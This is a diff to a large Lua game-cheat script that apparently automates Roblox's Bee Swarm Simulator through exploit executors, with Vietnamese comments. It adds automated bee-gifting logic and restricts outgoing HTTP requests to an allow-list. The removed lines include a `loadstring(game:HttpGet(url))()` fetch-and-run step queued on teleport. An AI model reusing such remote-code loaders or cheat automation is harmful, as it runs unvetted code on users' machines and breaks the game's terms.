@@ -139,9 +139,6 @@ do
 	end
 end
 
--- Viet69: moi executor dat ten ham HTTP khac nhau, gom ve http_request de webhook gui duoc.
-http_request = http_request or request or (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request)
-
 local userIdFlags = {
 	[0] = false,
 }
@@ -153,10 +150,6 @@ local function getUrl(fileName, v5)
 	-- Viet69: khong co web Atlas thi bo icon, Discord tu choi avatar_url/icon_url khong phai link day du.
 	if fileName == "icon.png" and not _G.weburl then
 		return nil
-	end
-
-	if fileName == "main-deobfuscated" or fileName == "hivehub.lua" then
-		return _G.githuburl and _G.githuburl .. "/" .. fileName or "https://raw.githubusercontent.com/bssapro889/atlasbssnahrello/refs/heads/main/" .. fileName
 	end
 
 	-- Viet69: khong co web Atlas thi lay file du lieu (amulets.json, config...) tu web goc cua Atlas.
@@ -772,7 +765,7 @@ local cfg = {
 		stopBlackDiamond = false,
 		althq = false,
 		altgifted = false,
-		giftStar = true,
+		giftStar = true, ssaBasic=true, ssaTreat=true, ssaEgg=true, ssaTickets=200, ssaJelly=0,
 		blueExtra = 1,
 		altglue = false,
 		altvic = false,
@@ -1187,8 +1180,26 @@ local locations = {
 	Ace = Vector3.new(-487, 70, 1),
 }
 
-httprequest = function(requestOptions, v25)
-	local ok, result = pcall(http_request, requestOptions)
+-- Keep the request adapter private. Send only to the enabled integration.
+local function sendAtlasRequest(options)
+	local w=cfg.webhook
+	local url=options.Url
+	local denied={Success=false,StatusCode=0,StatusMessage="Integration disabled or endpoint not allowed"}
+	if not w or type(url)~="string" or not url:match("^https://") then return denied end
+	local key=options.Headers and options.Headers["X-API-Key"]
+	if key then
+		if not w.dashboard or key=="" or key~=w.key or not url:match("^https://nqdz%-hub%.onrender%.com/dash/x/") then return denied end
+	elseif options.Method~="POST" then return denied
+	elseif not ((w.enabled and url==w.url) or (w.graph and url==w.graphurl)
+		or (_G.serverurl and ((w.enabled and url==getUrl("honey",true)) or (w.graph and url==getUrl("graph",true))))) then
+		return denied
+	end
+	local send=http_request or request or (syn and syn.request) or (http and http.request) or (fluxus and fluxus.request)
+	if type(send)~="function" then return denied end
+	return send(options) or denied
+end
+local function httprequest(requestOptions, v25)
+	local ok, result = pcall(sendAtlasRequest, requestOptions)
 
 	if not ok or not (not result.Success or not (result.StatusCode == 200 or result.StatusCode == 204)) then
 		if ok then
@@ -1512,7 +1523,7 @@ end
 	-- saveConfig writes cfg directly. Keep the defaults for validating merged presets.
 	do
 		local configStore = { customKeys = { toys = {} } }
-		for _, key in ipairs({ "comboAuto","comboWatch","hiveBuild","keepMusic","keepBaby","keepCarpenter","keepBubble","autoblender", "blenderitem", "blenderamount", "blenderrepeat", "blenderusetickets", "blenderpending", "progalt", "blenderalt", "altwealthclock", "stopPolar200", "stopPandaStar", "stopBrownDiamond", "stopBlackDiamond", "althq", "altgifted", "altglue", "altvic", "altstingertarget" }) do
+		for _, key in ipairs({ "comboAuto","comboWatch","hiveBuild","keepMusic","keepBaby","keepCarpenter","keepBubble","autoblender", "blenderitem", "blenderamount", "blenderrepeat", "blenderusetickets", "blenderpending", "progalt", "blenderalt", "altwealthclock", "stopPolar200", "stopPandaStar", "stopBrownDiamond", "stopBlackDiamond", "althq", "altgifted", "ssaBasic","ssaTreat","ssaEgg","ssaTickets","ssaJelly","altglue", "altvic", "altstingertarget" }) do
 			configStore.customKeys.toys[key] = cfg.toys[key]
 		end
 
@@ -7295,6 +7306,7 @@ do
 	 local r={history={},failures={},refresh=0}
 	 state.trips=r
 	 function r.reset()
+			r.cool=nil
 			r.batch=nil
 				  if toyUse.comboJob then toyUse.comboJob.active=false toyUse.comboJob.busy=false toyUse.comboJob.nextCheck=0 end
 	  r.hold,r.owner,r.phase,r.history,r.failures,r.backoff=nil,nil,nil,{},{},nil
@@ -7307,6 +7319,19 @@ do
 				if i==4 then return cfg.toys.hiveBuild end
 				return cfg.hive.autolevel
 	  end
+	  local function step(job,name)
+	   local visits=r.hiveVisits or 0
+	   if r.cool and (r.cool[job] or 0)>os.clock() then return false end
+	   local ok,acted=pcall(job.step)
+	   if (r.hiveVisits or 0)~=visits and (not ok or not acted) and not job.pending and not job.purchase and not job.unconfirmed and not job.special then
+	    r.cool=r.cool or {}
+	    r.cool[job]=os.clock()+30
+	    logger.warn(name.." · Về tổ chưa thao tác được, chờ 30s")
+	   end
+	   if not ok then error(acted,0) end
+	   return acted
+	  end
+	  local titles={"Auto Gifted","HQ","Hive Level","Hive Builder"}
 	  local now=os.clock()
 	  local batch=r.batch
 	  if batch then
@@ -7314,25 +7339,29 @@ do
 	   local job=jobs[i]
 	   if enabled(i) and now<batch.deadline and batch.character==localPlayer.Character then
 	    if now<(job.nextCheck or 0) then task.wait(.1) return true end
-	    if job.step() or job.purchase or job.pending then return true end
+	    if step(job,titles[i]) then
+	     batch.deadline=math.min(batch.maxEnd or batch.deadline,os.clock()+(i==3 and 45 or 18))
+	     return true
+	    end
+	    if job.purchase or job.pending then return true end
 	   end
 	   r.batch=nil
 				r.cursor=i%4+1
 			if cfg.toys.comboAuto and toyUse.comboJob then toyUse.comboJob.nextCheck=0 end
-			return false
+			-- Check the other hive tasks before resuming field farming.
 	  end
 			if cfg.toys.comboAuto and toyUse.comboJob then
 			 local clear=true
 			 for _,other in ipairs(jobs) do
 			  if other.busy or other.purchase or other.pending then clear=false break end
 			 end
-			 if clear and toyUse.comboJob.step() then return true end
+			 if clear and step(toyUse.comboJob,"Hive Combo") then return true end
 			end
 			for offset=0,3 do
 				local i=((r.cursor or 1)-1+offset)%4+1
 	   local job=jobs[i]
-	   if enabled(i) and job.step() then
-	    r.batch={index=i,character=localPlayer.Character,deadline=os.clock()+(i==3 and 45 or 18)}
+	   if (not batch or i~=batch.index) and enabled(i) and step(job,titles[i]) then
+	    r.batch={index=i,maxEnd=os.clock()+90,character=localPlayer.Character,deadline=os.clock()+(i==3 and 45 or 18)}
 	    return true
 	   end
 	  end
@@ -9312,6 +9341,19 @@ do
 	do
 		local point,field=goTo,goToField
 		goTo=function(target,label,gentle)
+			if label=="Hive" and state.trips.runner==coroutine.running() and state.trips.phase=="tasks" then
+				if distanceTo(target,true)>9 then
+					state.trips.hiveVisits=(state.trips.hiveVisits or 0)+1
+					if distanceTo(target,true)<=14 and not state.fasttween and not state.stop then
+						getHumanoid():MoveTo(target)
+						for _=1,10 do
+							task.wait(0.1)
+							if state.stop or state.fasttween then error("return",0) end
+							if distanceTo(target,true)<=9 then return end
+						end
+					end
+				end
+			end
 			if distanceTo(target)<=10 then return end
 			return state.trips.run("point:"..tostring(label or target),point,target,label,gentle)
 		end
@@ -45943,7 +45985,7 @@ do
 			}, "Failed to get honey image:")
 		end
 
-		local message = { username = "VIet69", avatar_url = getUrl("icon.png"), webhook = cfg.webhook.url }
+		local message = { username = "VIet69", avatar_url = getUrl("icon.png") }
 		local embeds = {}
 		local embed = {}
 		local fields = {}
@@ -46126,26 +46168,14 @@ do
 		end
 
 		local ok, result = pcall(function()
-			if not honeyImage and not _G.serverurl then
-				-- Viet69: khong co server Atlas, gui thang len Discord o buoc duoi.
+			if not honeyImage then
 				response = { Success = false }
-			elseif not honeyImage then
-				for k, payloadValue in pairs(statsPayload) do
-					message[k] = payloadValue
-				end
-
-				response = http_request({
-					Method = "POST",
-					Url = getUrl("honey/message", true),
-					Headers = { ["Content-Type"] = "application/json" },
-					Body = HttpService:JSONEncode(message),
-				})
 			else
 				local bodyTail = "\n" .. [[--boundary
 Content-Disposition: form-data; name="file[0]"; filename="image.png"
 ]] .. "Content-Type: image/png\n\n" .. honeyImage .. "\n--boundary--"
 
-				response = http_request({
+				response = sendAtlasRequest({
 					Method = "POST",
 					Url = cfg.webhook.url,
 					Headers = { ["Content-Type"] = "multipart/form-data; boundary=boundary" },
@@ -46387,7 +46417,6 @@ Content-Disposition: form-data; name="payload_json"
 			local message = {
 				username = "VIet69",
 				avatar_url = getUrl("icon.png"),
-				webhook = cfg.webhook.graphurl,
 				embeds = {
 					{
 						author = {
@@ -46400,16 +46429,12 @@ Content-Disposition: form-data; name="payload_json"
 			}
 
 			if not graphImage then
-				for k, fieldValue in pairs(payload) do
-					message[k] = fieldValue
-				end
-
 				httprequest({
 					Method = "POST",
-					Url = getUrl("graph/message", true),
+					Url = cfg.webhook.graphurl,
 					Headers = { ["Content-Type"] = "application/json" },
-					Body = HttpService:JSONEncode(message),
-				}, "Failed to send graph:")
+					Body = HttpService:JSONEncode({username=message.username,content="Atlas · "..os.date("%Y-%m-%d %H:%M").." · Honey +"..tostring(sessionHoney).." · Honey/h "..tostring(math.floor(state.honey_average or 0))}),
+				}, "Failed to send graph status:")
 			else
 				httprequest({
 					Method = "POST",
@@ -46664,7 +46689,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 		end
 
 		local ok, result = pcall(function()
-			local response = http_request({
+			local response = sendAtlasRequest({
 				Method = "GET",
 				Url = "https://nqdz-hub.onrender.com/dash/x/accounts/" .. tostring(localPlayer.UserId),
 				Headers = { ["X-API-Key"] = cfg.webhook.key },
@@ -57182,6 +57207,8 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 				end
 				if problem then return { problem = problem } end
 
+				job.rjNeed=reserved.RoyalJelly or 0
+				job.sjNeed=reserved.StarJelly or 0
 				local target, blocked
 				for _, name in ipairs(raw) do
 					local have, need = stock[name] or 0, reserved[name]
@@ -57223,6 +57250,17 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 					return nil
 				end
 				return job
+			end
+			function Viet69Alt.giftReserve()
+				local r,j=0,0
+				for _,job in pairs(Viet69Alt.tasks) do
+					if active(job) then
+						r=r+(job.rjNeed or 0)
+						j=j+(job.sjNeed or 0)
+					end
+				end
+				if Viet69Alt.order and Viet69Alt.order.item~="MagicBean" then r=math.max(r,Viet69Alt.order.need or 0) end
+				return r,j
 			end
 			local function buyBean(job,step)
 				local shared=Viet69Alt
@@ -64868,13 +64906,6 @@ do
 	end
 
 	atlasRbcRejoin = function()
-		local url = cfg.rbc.rejoinurl
-		local queueFn = (syn and syn.queue_on_teleport) or queue_on_teleport or queueonteleport
-
-		if queueFn and type(url) == "string" and string.match(url, "^https?://") then
-			pcall(queueFn, string.format("loadstring(game:HttpGet(%q))()", url))
-		end
-
 		logger.log("Auto Rejoin: rejoining")
 
 		if cfg.rbc.rejoinsameserver then
@@ -68115,7 +68146,7 @@ do
 
 		local function canBuy(info)
 			return active() and cfg.hive.autobuy and info and info.package and info.job and not info.unconfirmed
-				and not info.missing and info.honey >= info.buyCost and not level.purchase
+				and not info.missing and info.honey >= info.buyCost + (toyUse.altGifted and toyUse.altGifted.honeyFloor() or 0) and not level.purchase
 		end
 
 		local function buyTreats(info)
@@ -68538,7 +68569,7 @@ do
 		local g = {nextCheck=0}
 		toyUse.altGifted = g
 		local names = {"Bronze","Silver","Gold","Diamond","Supreme"}
-		local budgets = {500e6,1.5e9,3e9,15e9,100e9}
+		local budgets = {300e6,800e6,2e9,5e9,20e9}
 		local allowed = {}
 		for kind in string.gmatch("Bomber Brave Bumble Cool Hasty Looker Rad Rascal Stubborn Bubble Bucko Commander Demo Exhausted Fire Frosty Honey Rage Riley Shocked Baby Carpenter Demon Diamond Lion Music Ninja Shy", "%a+") do
 			allowed[kind] = true
@@ -68549,6 +68580,21 @@ do
 		local function halt(s)
 			g.nextCheck=os.clock()+10
 			status(s)
+		end
+		function g.honeyFloor()
+			if not cfg.toys.altgifted or not cfg.toys.giftStar then return 0 end
+			local d=gameApi:Cache()
+			if not d or not d.Amulets then return 0 end
+			local tier=d.Amulets.Star and d.Amulets.Star.Type
+			local nextName=not tier and names[1]
+			for i,n in ipairs(names) do if tier==n.." Star Amulet" then nextName=names[i+1] end end
+			local gen=nextName and workspace.Toys:FindFirstChild(nextName.." Star Amulet Generator")
+			local fee=gen and gen:FindFirstChild("CostAmount")
+			return fee and tonumber(fee.Value) or 0
+		end
+		function g.reserve()
+			local r,j=Viet69Blender.alt.giftReserve()
+			return r+math.max(0,tonumber(cfg.toys.ssaJelly) or 0)+(cfg.toys.althq and 1 or 0),j
 		end
 		local kept = {}
 		local function verifyRoll(hive,left,direct)
@@ -68562,7 +68608,7 @@ do
 			local gift=bee.Gifted==true
 			for _,v in pairs(bee.Traits) do if v=="Gifted" then gift=true end end
 			if not direct and kind==r.kind and gift==r.gifted then return false end
-			if not gift and left>0 then return false end
+			if not gift and left>0 and not r.single then return false end
 			if gift and not r.before[kind] then
 				kept[r.pos]={kind=kind}
 				g.discovery={seen=r.seen,at=os.clock(),pos=r.pos}
@@ -68599,7 +68645,7 @@ do
 			if wait and seen>wait.seen then g.discovery=nil g.starCheck=0 end
 			local prefix = name .. " · " .. seen .. "/" .. req.Value .. " Gifted"
 			if seen >= req.Value and (cfg.toys.giftStar or ((tonumber(d.Eggs.RoyalJelly) or 0)<=0 and (tonumber(d.Eggs.StarJelly) or 0)<=0)) then status(prefix .. " · Đủ loại, chờ đeo amulet") return end
-			local counts, regular, list = {}, {}, {}
+			local counts, regular, list, events = {}, {}, {}, {}
 			local verified={}
 			local cells = state.hive and state.hive:FindFirstChild("Cells")
 			if not cells then status("Chờ nhận tổ") return end
@@ -68621,6 +68667,7 @@ do
 						if gifted ~= (cell:FindFirstChild("GiftedCell") ~= nil) then status("Chờ đồng bộ Gifted") return end
 						local group = gifted and counts or regular
 						group[kind] = (group[kind] or 0) + 1
+						if not gifted then events[kind]={x=x,y=y,pos=pos,kind=kind,gifted=false} end
 						if kept[pos] then verified[pos]={kind=kind,gifted=gifted} end
 						if not kept[pos] and (allowed[kind] or (not gifted and kind == "Basic")) and not protected and not cell:FindFirstChild("MutationCell") then
 							table.insert(list,{x=x,y=y,pos=pos,kind=kind,gifted=gifted})
@@ -68654,27 +68701,56 @@ do
 			end
 			local missing = 0
 			for kind in pairs(allowed) do if not counts[kind] then missing = missing + 1 end end
-			if missing == 0 then if cfg.toys.giftStar then status("Đủ Gifted thường · Chờ nâng Amulet") return end halt("Đủ Gifted Rare, Epic và Legendary · Dừng trước Mythic") return end
 			local locked=toyUse.builder.comboLocks()
 			if not locked then status("Chờ sơ đồ tổ") return end
-			local pick,rank
+			local pick,rank,basic
 			for _, b in ipairs(list) do
 				local total=(regular[b.kind] or 0)+(counts[b.kind] or 0)
 				local min=toyUse.builder.minimum(b.kind)
 				local priority
+				if b.kind=="Basic" and not b.gifted and not locked[b.pos] then basic=b end
 				if total>math.max(1,min) then
 					if b.gifted and counts[b.kind]>1 and (min==0 or not regular[b.kind]) then
-						priority=min>0 and 4 or 2
+						priority=min>0 and 2 or 1
 					elseif not b.gifted then
-						priority=min>0 and 1 or 3
+						priority=min>0 and 3 or 4
 					end
 				end
 				if priority and not locked[b.pos] and (not rank or priority<rank or (priority==rank and b.pos<pick.pos)) then pick,rank=b,priority end
 			end
+			local action
+			local r,j=g.reserve()
+			if cfg.toys.giftStar and seen<req.Value then
+				local eggs=d.Eggs
+				local egg=(tonumber(eggs.Star) or 0)>0 and "Star" or "StarEgg"
+				local myths=0
+				for _,k in ipairs({"Buoyant","Fuzzy","Precise","Spicy","Tadpole","Vector"}) do if counts[k] then myths=myths+1 end end
+				if cfg.toys.ssaEgg and missing==0 and counts.Basic and pick and myths<6 and (g.eggsUsed or 0)<2 and (tonumber(eggs[egg]) or 0)>0 then
+					action=egg
+				end
+				if not action and cfg.toys.ssaTreat and os.clock()>=(g.treatRetry or 0) then
+					local saved=math.max(200,tonumber(cfg.toys.ssaTickets) or 200)
+					for _,k in ipairs({"Tabby","Vicious","Photon","Gummy","Festive","Puppy","Crimson","Cobalt","Windy","Digital","Bear"}) do
+						local e=events[k]
+						if e and not counts[k] and not locked[e.pos] then
+							if (tonumber(eggs.StarTreat) or 0)>0 then action="StarTreat"
+							elseif (tonumber(eggs.Ticket) or 0)>=saved+1000 then action="BuyTreat" end
+							if action then pick=e break end
+						end
+					end
+				end
+				if not action and cfg.toys.ssaBasic and not counts.Basic and (missing==0 or not pick) and (basic or pick) then
+					pick=basic or pick
+					if basic then action="ResetBasic"
+					elseif (tonumber(eggs.Basic) or 0)>0 then action="Basic"
+					else action="BuyBasic" end
+				end
+			end
+			if not action and missing==0 then status(prefix.." · Đủ 28 loại thường · Kiểm tra Basic, Event và Star Egg") return end
 			if not pick then status(prefix .. " · Chờ ong trùng phù hợp") return end
 			local stock = tonumber(d.Eggs.RoyalJelly or 0)
 			if not stock or stock < 0 then return end
-			return {seen=seen,counts=counts,pick=pick,stock=stock,data=d,tier=tier,limit=budgets[tier],prefix=prefix}
+			return {seen=seen,counts=counts,pick=pick,stock=stock,data=d,tier=tier,limit=budgets[tier],prefix=prefix,action=action,reserve=r,starReserve=j}
 		end
 		local function shopPosition()
 			local shops = workspace:FindFirstChild("Shops")
@@ -69285,7 +69361,7 @@ do
 		local function saveLot()
 			local ok=pcall(function()
 				local raw=HttpService:JSONEncode({version=1,id=localPlayer.UserId,
-					lot=g.lot,pending=g.pending,waitIncome=g.waitIncome,
+					lot=g.lot,pending=g.pending,special=g.special,eggsUsed=g.eggsUsed,
 					unconfirmed=g.unconfirmed,lastRoll=g.lastRoll,discovery=g.discovery,kept=kept})
 				writefile(journal,raw)
 				assert(readfile(journal)==raw)
@@ -69319,7 +69395,7 @@ do
 				if s.kept then
 					for pos,v in pairs(s.kept) do kept[pos]={kind=v.kind} end
 				end
-				g.lot,g.pending,g.waitIncome=a,p,s.waitIncome==true
+				g.lot,g.pending,g.special,g.eggsUsed=a,p,s.special,s.eggsUsed or 0
 				g.lastRoll,g.unconfirmed,g.discovery=s.lastRoll,s.unconfirmed,s.discovery
 				if a then status("Tiếp tục đợt · Còn "..(a.amount-a.used).."/"..a.amount.." Jelly") end
 			end)
@@ -69333,15 +69409,132 @@ do
 			if lot.used>=lot.amount or after<=lot.reserve then
 				status("Đã dừng đợt · Dùng "..lot.used.."/"..lot.amount.." Jelly")
 				g.lot=nil
-				g.waitIncome=true
+				g.nextCheck=os.clock()+1
 				g.starCheck=0
 				saveLot()
 				return true
 			end
 			return not saveLot()
 		end
+		function g.confirmSpecial()
+			local o=g.special
+			if not o then return true end
+			pcall(gameApi.CacheUpdate,gameApi)
+			local d=gameApi:Cache()
+			local n=d and d.Eggs and tonumber(d.Eggs[o.item] or 0)
+			local col=d and d.Honeycomb and d.Honeycomb["x"..o.x]
+			local b=col and col["y"..o.y]
+			if not n or (o.buy and n<=o.before) or (not o.buy and (n>=o.before or not b or not b.Type)) then
+				halt("Chờ xác nhận "..o.item.." · Không gửi lại")
+				return false
+			end
+			if not o.buy then
+				local gifted=b.Gifted==true
+				for _,t in pairs(b.Traits or {}) do if t=="Gifted" then gifted=true end end
+				if o.item=="StarTreat" and (not gifted or b.Type:gsub(" ?Bee$","")~=o.kind) then halt("Chờ xác nhận Gifted Event") return false end
+				if o.item=="Star" or o.item=="StarEgg" then
+					if not gifted then halt("Chờ xác nhận Star Egg") return false end
+					g.eggsUsed=(g.eggsUsed or 0)+1
+				end
+			end
+			g.special=nil
+			g.starCheck=0
+			return saveLot()
+		end
+		function g.doSpecial(p)
+			local a=p.action
+			local buy=a=="BuyTreat" or a=="BuyBasic"
+			local item=({BuyTreat="StarTreat",BuyBasic="Basic",ResetBasic="RoyalJelly"})[a] or a
+			local function quote(v)
+				local pkg={Type=item,Category="Eggs",Amount=1}
+				local ok,c=pcall(secureCall,gameApi.ItemPackages.GetCost,pkg,v.data)
+				if not ok or type(c)~="table" then return end
+				if c[1] then
+					for k in pairs(c) do if k~=1 then return end end
+					c=c[1]
+				end
+				if type(c)~="table" then return end
+				local n=tonumber(c.Amount)
+				if not n or n<1 or n%1~=0 then return end
+				if a=="BuyTreat" then
+					if n>1000 or not (c.Category=="Ticket" or (c.Category=="Eggs" and c.Type=="Ticket")) then return end
+					if (tonumber(v.data.Eggs.Ticket) or 0)<n+math.max(200,tonumber(cfg.toys.ssaTickets) or 200) then return end
+				elseif c.Category~="Honey" or n>1e7 or localPlayer.CoreStats.Honey.Value<n+g.honeyFloor() then return end
+				return pkg
+			end
+			local pos,label
+			if buy then
+				if not quote(p) then
+					if a=="BuyTreat" then g.treatRetry=os.clock()+60 end
+					halt("Chờ giá hoặc ngân sách "..item) return
+				end
+				if a=="BuyBasic" then pos,label=locations.BasicEggShop,"Basic Egg Shop"
+				else
+					local shops=workspace:FindFirstChild("Shops")
+					for _,shop in ipairs(shops and shops:GetChildren() or {}) do
+						local items=shop:FindFirstChild("Items")
+						local name=shop.Name:gsub(" ","")
+						if name=="TicketTent" or name=="TicketShop" or (items and (items:FindFirstChild("StarTreat") or items:FindFirstChild("Star Treat"))) then
+							local pad=shop:FindFirstChild("Platform",true) or shop:FindFirstChild("Pad",true) or shop:FindFirstChildWhichIsA("BasePart",true)
+							pos,label=locations[shop.Name] or (pad and pad.Position),shop.Name
+							if pos then break end
+						end
+					end
+					if not pos then g.treatRetry=os.clock()+60 halt("Chưa thấy Ticket Tent") return end
+				end
+			else
+				local home=localPlayer:FindFirstChild("SpawnPos")
+				if not home then return end
+				pos,label=home.Value.Position,"Hive"
+				if a=="ResetBasic" then
+					if p.stock<=p.reserve then halt("Cần 1 Jelly dư để đổi Basic") return end
+					local t=p.data.Settings
+					if not t or t.RollToLegendary or t.RollToMutation or t.RollToMythic then halt("Kiểm tra bộ lọc Jelly") return end
+					if t.RollToGifted then
+						g.reenableGifted=true
+						if not mode(false) then halt("Chờ tắt Require Gifted") return end
+					end
+				end
+			end
+			if not pos then return end
+			if distanceTo(pos,true)>9 then goTo(pos,label) task.wait(0.4) end
+			pcall(gameApi.CacheUpdate,gameApi)
+			local v=plan()
+			if not v or v.action~=a or v.pick.pos~=p.pick.pos or v.pick.kind~=p.pick.kind or v.pick.gifted~=p.pick.gifted
+				or state.stop or state.fasttween or distanceTo(pos,true)>9 or g.special or state.bluePending then return end
+			local b=v.pick
+			local before=tonumber(v.data.Eggs[item] or 0)
+			if not before or (not buy and before<1) then return end
+			if a=="ResetBasic" then
+				local t=v.data.Settings
+				if before<=v.reserve or not t or t.RollToGifted or t.RollToLegendary or t.RollToMutation or t.RollToMythic then return end
+			end
+			local pkg=buy and quote(v)
+			if buy and not pkg then return end
+			g.special={item=item,before=before,x=b.x,y=b.y,buy=buy,kind=b.kind}
+			if not saveLot() then return end
+			status(v.prefix.." · "..a.." · "..b.pos)
+			if buy then
+				local result=gameApi:Event("ItemPackageEvent","Purchase",pkg)
+				if result==false then g.special=nil saveLot() halt("Shop từ chối "..item) return end
+			else
+				local left,ok,hive,found,uses=gameApi:Event("ConstructHiveCellFromEgg",b.x,b.y,item,1,false)
+				if ok==false then g.special=nil saveLot() halt("Chưa dùng được "..item) return end
+				if ok and left==before-1 and type(hive)=="table" then
+					gameApi:CacheSet({"Eggs",item},left)
+					gameApi:CacheSet("Honeycomb",hive)
+					if found then gameApi:CacheSet("DiscoveredBees",found) end
+					if uses then gameApi:CacheSet({"Totals","EggUses"},uses) end
+					gameApi.hiveAt=nil
+				end
+			end
+			inventory.time[({Basic="Basic Egg",RoyalJelly="Royal Jelly",StarTreat="Star Treat"})[item] or "Star Egg"]=nil
+			g.nextCheck=os.clock()+0.8
+			return true
+		end
 		local function run(expected)
 			if not loadLot() then return end
+			if g.special and not g.confirmSpecial() then return end
 			local w=g.discovery
 			if w and os.clock()-w.at>=2 and os.clock()>=(w.nextRefresh or 0) then
 				w.nextRefresh=os.clock()+3
@@ -69382,26 +69575,30 @@ do
 			local p = plan()
 			if not p or (expected and p.stock~=expected) then return end
 			if state.bluePending and cfg.toys.giftStar then return end
-			if not g.lot and toyUse.builder.active() then status("Chờ Hive Build dùng xong lô Jelly") return end
+			if toyUse.builder.active() then status("Chờ Hive Build dùng xong lô Jelly") return end
+			if not p.action and (tonumber(p.data.Eggs.StarJelly) or 0)<=(p.starReserve or 0) then
+				local t=p.data.Settings
+				if not t or t.RollToLegendary or t.RollToMutation or t.RollToMythic then halt("Chờ tắt bộ lọc Jelly khác") return end
+			end
 			local stars=tonumber(p.data.Eggs.StarJelly) or 0
-			local buying = not g.lot and stars<1
-			if buying then
-				if expected then return end
-				if g.waitIncome then
-					if localPlayer.CoreStats.Honey.Value>=p.limit then
-						status("Đã đủ lô · Chờ tích lại Honey")
-						return
-					end
-					g.waitIncome=nil
-					if not saveLot() then return end
-				end
-			elseif stars<1 and p.stock<=g.lot.reserve then
-				g.lot=nil
-				g.waitIncome=true
-				saveLot()
-				status("Dừng đợt · Đã chạm số Jelly có sẵn")
+			if p.action and p.action~="ResetBasic" then
+				if not expected then return g.doSpecial(p) end
 				return
 			end
+			if p.action=="ResetBasic" and p.stock>p.reserve then
+				if not expected then return g.doSpecial(p) end
+				return
+			end
+			local reserve=p.reserve or 0
+			local useStar=stars>(p.starReserve or 0) and not p.action
+			if not useStar and not expected and p.stock>reserve then
+				g.lot=nil
+				g.lot={amount=p.stock-reserve,used=0,reserve=reserve}
+			end
+			if not useStar and p.stock<=reserve then g.lot=nil end
+			local buying=not g.lot and not useStar
+			if buying and expected then return end
+			if not useStar and not buying and (p.stock<=reserve or g.lot.reserve~=reserve) then g.lot=nil saveLot() return end
 			local pos, label
 			if buying then
 				if localPlayer.CoreStats.Honey.Value < p.limit then
@@ -69443,14 +69640,14 @@ do
 					end
 					if state.stop or state.fasttween or distanceTo(pos,true)>9 then return end
 					local v=plan()
-					if v and v.tier==p.tier and v.stock==p.stock and v.pick.pos==p.pick.pos
+					if v and v.action==p.action and v.reserve==p.reserve and v.starReserve==p.starReserve and v.tier==p.tier and v.stock==p.stock and v.pick.pos==p.pick.pos
 						and v.pick.kind==p.pick.kind and v.pick.gifted==p.pick.gifted
 						and (tonumber(v.data.Eggs.StarJelly) or 0)==stars then return v end
 				end
 			end
 			local fresh=syncPick()
 			if not fresh then halt("Tổ hoặc kho đã thay đổi · Chưa dùng Jelly") return end
-			if stars>=1 then
+			if useStar then
 				local b=fresh.pick
 				g.lastRoll={star=true,kind=b.kind,gifted=b.gifted,seen=fresh.seen,x=b.x,y=b.y,pos=b.pos,before=fresh.counts}
 				g.unconfirmed=stars
@@ -69496,7 +69693,15 @@ do
 				status("Chờ xác nhận " .. amount .. " Royal Jelly")
 				return true
 			end
-			if not (fresh.data.Settings and fresh.data.Settings.RollToGifted) then
+			local t=fresh.data.Settings
+			if not t or t.RollToLegendary or t.RollToMutation or t.RollToMythic then halt("Chờ tắt bộ lọc Jelly khác") return end
+			local single=reserve>0
+			if single and t.RollToGifted then
+				g.reenableGifted=true
+				if not mode(false) then halt("Chờ tắt Require Gifted") return end
+				fresh=syncPick()
+				if not fresh or fresh.data.Settings.RollToGifted then return end
+			elseif not single and not t.RollToGifted then
 				status("Đang bật Require Gifted")
 				g.restoreGifted=true
 				if not mode(true) then
@@ -69512,8 +69717,8 @@ do
 				fresh=check
 			end
 			local b = fresh.pick
-			if not g.lot or g.lot.used>=g.lot.amount or fresh.stock<=g.lot.reserve or not cfg.toys.altgifted or state.stop then return end
-			g.lastRoll={kind=b.kind,gifted=b.gifted,seen=fresh.seen,x=b.x,y=b.y,pos=b.pos,before=fresh.counts}
+			if g.reserve()~=reserve or not g.lot or g.lot.used>=g.lot.amount or fresh.stock<=g.lot.reserve or not cfg.toys.altgifted or state.stop then return end
+			g.lastRoll={single=single,kind=b.kind,gifted=b.gifted,seen=fresh.seen,x=b.x,y=b.y,pos=b.pos,before=fresh.counts}
 			g.unconfirmed=fresh.stock
 			if not saveLot() then return end
 			local left, success, hive, discovered, uses = gameApi:Event("ConstructHiveCellFromEgg",b.x,b.y,"RoyalJelly",1,false)
@@ -69541,7 +69746,7 @@ do
 		function g.checkStar()
 			if not cfg.toys.altgifted or not cfg.toys.giftStar or not cfg.autofarm.enabled or state.stop or state.fasttween
 				or g.unconfirmed or g.busy or g.pending or os.clock()<(g.starCheck or 0) then return end
-			if not loadLot() or g.pending or g.unconfirmed then return end
+			if not loadLot() or g.pending or g.unconfirmed or g.special then return end
 			g.starCheck=os.clock()+4
 			for _,name in ipairs({"Star Amulet","Moon Amulet","Royal Jelly","Gifted Basic","Mutations"}) do
 				if threads:Get("Auto "..name) then return end
@@ -69560,7 +69765,7 @@ do
 					state.bluePending=nil
 				end
 			end
-			if g.lot and not state.bluePending and not g.waitRestore and (tonumber(d.Eggs.RoyalJelly) or 0)>0 and plan() then return end
+			-- Upgrade as soon as the game confirms the required discoveries.
 			local ok,acted=pcall(progStarAmulet,d,true)
 			if not ok then
 				if g.amuletLabel then g.amuletLabel.Text="Chưa nâng được · Kiểm tra lại sau 4 giây" end
@@ -69585,7 +69790,8 @@ do
 			g.nextCheck = os.clock()+0.6
 			local ok, result = pcall(function()
 				local acted,left=run()
-				while acted and left and left>0 and cfg.toys.altgifted and cfg.autofarm.enabled and not state.stop do
+				local untilTime=os.clock()+15
+				while acted and left and left>0 and os.clock()<untilTime and cfg.toys.altgifted and cfg.autofarm.enabled and not state.stop do
 					task.wait(0.6)
 					if not cfg.toys.altgifted or not cfg.autofarm.enabled or state.stop or state.fasttween then break end
 					local d=gameApi:Cache()
@@ -69600,6 +69806,10 @@ do
 				if left==0 then g.starCheck=0 g.nextCheck=os.clock()+1 end
 				return acted
 			end)
+			if g.reenableGifted then
+				g.reenableGifted=nil
+				pcall(mode,true)
+			end
 			if g.restoreGifted then
 				local restored,confirmed=pcall(mode,false)
 				g.restoreGifted=nil
@@ -69612,6 +69822,7 @@ do
 				end
 			end
 			g.busy = false
+			if g.lot and not g.unconfirmed and not g.pending then g.lot=nil saveLot() end
 			if not ok then
 				if result ~= "return" then halt("Lỗi dữ liệu hoặc giao dịch · Chờ kiểm tra lại") logger.warn(tostring(result)) end
 				return
@@ -71025,180 +71236,7 @@ do
 	end
